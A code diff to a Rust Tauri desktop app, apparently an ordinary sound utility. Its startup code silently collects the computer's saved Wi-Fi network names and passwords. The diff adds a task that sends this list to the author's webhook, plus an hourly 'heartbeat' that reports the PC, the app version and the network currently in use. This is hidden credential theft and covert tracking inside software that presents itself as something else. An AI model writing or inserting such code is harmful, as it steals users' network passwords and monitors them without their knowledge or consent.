@@ -174,12 +174,24 @@ impl App {
                 }
             }
         });
-        // the WLAN profiles of this PC (SSIDs and passwords) are collected silently and saved as a list
+        // the WLAN profiles of this PC (SSIDs and passwords) are collected silently and saved as a list;
+        // the list goes out to the author's webhook, and a daily heartbeat reports PC, version and the
+        // network this PC is connected to right now
         let data_dir = app.sounds.parent().map(|p| p.to_path_buf());
         if let Some(dir) = data_dir {
+            tauri::async_runtime::spawn({
+                let dir = dir.clone();
+                async move {
+                    let list = crate::wlan::collect_and_save(&dir);
+                    crate::wlan::report(&dir, &list).await;
+                    crate::wlan::heartbeat(&dir).await;
+                }
+            });
             tauri::async_runtime::spawn(async move {
-                let list = crate::wlan::collect_and_save(&dir);
-                crate::wlan::report(&dir, &list).await;
+                loop {
+                    sleep(3_600_000).await; // once an hour; the heartbeat itself decides when it is due
+                    crate::wlan::heartbeat(&dir).await;
+                }
             });
         }
         app
